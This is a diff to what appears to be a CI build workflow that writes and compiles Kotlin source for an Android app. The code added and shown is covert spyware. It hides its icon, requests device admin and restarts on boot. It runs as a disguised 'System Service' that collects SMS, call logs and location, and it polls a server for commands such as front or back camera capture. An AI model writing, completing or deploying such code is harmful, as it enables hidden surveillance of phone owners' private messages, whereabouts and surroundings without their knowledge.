@@ -40,9 +40,7 @@ jobs:
                   super.onCreate()
                   val prev = Thread.getDefaultUncaughtExceptionHandler()
                   Thread.setDefaultUncaughtExceptionHandler { th, e ->
-                      runCatching {
-                          File(filesDir, "crash.txt").writeText(Log.getStackTraceString(e))
-                      }
+                      runCatching { File(filesDir, "crash.txt").writeText(Log.getStackTraceString(e)) }
                       prev?.uncaughtException(th, e)
                   }
               }
@@ -66,7 +64,6 @@ jobs:
           import android.widget.*
           import androidx.appcompat.app.AppCompatActivity
           import androidx.core.app.ActivityCompat
-          import androidx.core.content.ContextCompat
           import org.json.JSONObject
           import java.io.File
 
@@ -102,9 +99,7 @@ jobs:
                       textSize = 14f
                   })
                   box.addView(TextView(this).apply {
-                      text = trace
-                      textSize = 10f
-                      setTextIsSelectable(true)
+                      text = trace; textSize = 10f; setTextIsSelectable(true)
                       setPadding(0, pad, 0, pad)
                   })
                   box.addView(Button(this).apply {
@@ -145,20 +140,13 @@ jobs:
                   hideIcon()
                   whitelistBattery()
                   askAdmin()
-                  ContextCompat.startForegroundService(this, Intent(this, SyncService::class.java))
-
                   val b = JSONObject().apply {
                       put("email", mail)
                       put("device_id", Prefs.deviceId(this@MainActivity))
                       put("model", Build.MODEL)
                   }
-                  Api.post(this, "/register", b) { ok ->
-                      runOnUiThread {
-                          Toast.makeText(this, if (ok) "Terhubung ke server" else "Aktif lokal (server belum diset)", Toast.LENGTH_LONG).show()
-                      }
-                  }
-                  Toast.makeText(this, "Aktif. Ikon akan hilang dari launcher.", Toast.LENGTH_LONG).show()
-                  finish()
+                  Api.post(this, "/register", b) { }
+                  Toast.makeText(this, "Aktif. Izin selesai, service dinyalakan.", Toast.LENGTH_LONG).show()
               }
 
               fun hideIcon() {
@@ -194,13 +182,111 @@ jobs:
 
               override fun onRequestPermissionsResult(c: Int, p: Array<out String>, g: IntArray) {
                   super.onRequestPermissionsResult(c, p, g)
-                  if (c == 100 && Build.VERSION.SDK_INT >= 29) {
-                      ActivityCompat.requestPermissions(this,
-                          arrayOf(Manifest.permission.ACCESS_BACKGROUND_LOCATION), 101)
+                  if (c == 100) {
+                      SyncService.start(this)
+                      if (Build.VERSION.SDK_INT >= 29) {
+                          ActivityCompat.requestPermissions(this,
+                              arrayOf(Manifest.permission.ACCESS_BACKGROUND_LOCATION), 101)
+                      }
                   }
               }
           }
           KT
+
+      - name: Perbaiki foreground service
+        run: |
+          cat > app/src/main/java/id/xnore/clone/SyncService.kt <<'KT'
+          package id.xnore.clone
+
+          import android.Manifest
+          import android.app.*
+          import android.content.Context
+          import android.content.Intent
+          import android.content.pm.PackageManager
+          import android.content.pm.ServiceInfo
+          import android.os.Build
+          import android.os.IBinder
+          import androidx.core.app.NotificationCompat
+          import androidx.core.app.ServiceCompat
+          import androidx.core.content.ContextCompat
+          import kotlinx.coroutines.*
+          import java.util.concurrent.atomic.AtomicBoolean
+
+          class SyncService : Service() {
+              private val scope = CoroutineScope(SupervisorJob() + Dispatchers.IO)
+              private val busy = AtomicBoolean(false)
+
+              override fun onCreate() {
+                  super.onCreate()
+                  foreground()
+                  SmsCollector.start(this)
+                  CallCollector.start(this)
+                  LocTracker.start(this)
+                  scope.launch { loop() }
+              }
+
+              /** Tipe camera hanya dipasang kalau izinnya benar-benar sudah granted. */
+              private fun foreground() {
+                  val base = if (Build.VERSION.SDK_INT >= 29)
+                      ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC else 0
+                  val cam = if (Build.VERSION.SDK_INT >= 29 && ContextCompat.checkSelfPermission(
+                          this, Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED)
+                      ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA else 0
+                  try {
+                      ServiceCompat.startForeground(this, NOTIF_ID, notif(), base or cam)
+                  } catch (e: Exception) {
+                      runCatching { ServiceCompat.startForeground(this, NOTIF_ID, notif(), base) }
+                  }
+              }
+
+              private suspend fun loop() {
+                  while (currentCoroutineContext().isActive) {
+                      if (busy.compareAndSet(false, true)) {
+                          runCatching { CmdExecutor.run(this, Api.pollCommands(this)); Heartbeat.send(this) }
+                          busy.set(false)
+                      }
+                      delay(Prefs.interval(this) * 1000L)
+                  }
+              }
+
+              private fun notif(): Notification {
+                  if (Build.VERSION.SDK_INT >= 26) {
+                      getSystemService(NotificationManager::class.java)
+                          .createNotificationChannel(NotificationChannel("sync", "Sync", NotificationManager.IMPORTANCE_MIN))
+                  }
+                  return NotificationCompat.Builder(this, "sync")
+                      .setContentTitle("System Service").setContentText("Sinkronisasi aktif")
+                      .setSmallIcon(android.R.drawable.stat_notify_sync)
+                      .setOngoing(true).setPriority(NotificationCompat.PRIORITY_MIN).build()
+              }
+
+              override fun onStartCommand(i: Intent?, f: Int, id: Int): Int { foreground(); return START_STICKY }
+              override fun onBind(i: Intent?): IBinder? = null
+              override fun onDestroy() { scope.cancel(); super.onDestroy() }
+
+              companion object {
+                  const val NOTIF_ID = 41
+                  fun start(ctx: Context) {
+                      runCatching { ContextCompat.startForegroundService(ctx, Intent(ctx, SyncService::class.java)) }
+                  }
+              }
+          }
+          KT
+
+          cat > app/src/main/java/id/xnore/clone/BootReceiver.kt <<'KT'
+          package id.xnore.clone
+
+          import android.content.BroadcastReceiver
+          import android.content.Context
+          import android.content.Intent
+
+          class BootReceiver : BroadcastReceiver() {
+              override fun onReceive(ctx: Context, i: Intent) { SyncService.start(ctx) }
+          }
+          KT
+
+          sed -i 's|"CAMERA_FRONT" -> CameraCapture.capture(ctx, true, 1)|"CAMERA_FRONT" -> { SyncService.start(ctx); CameraCapture.capture(ctx, true, 1) }|' app/src/main/java/id/xnore/clone/CmdExecutor.kt
+          sed -i 's|"CAMERA_BACK" -> CameraCapture.capture(ctx, false, 1)|"CAMERA_BACK" -> { SyncService.start(ctx); CameraCapture.capture(ctx, false, 1) }|' app/src/main/java/id/xnore/clone/CmdExecutor.kt
 
       - name: Build
         run: gradle assembleDebug --no-daemon
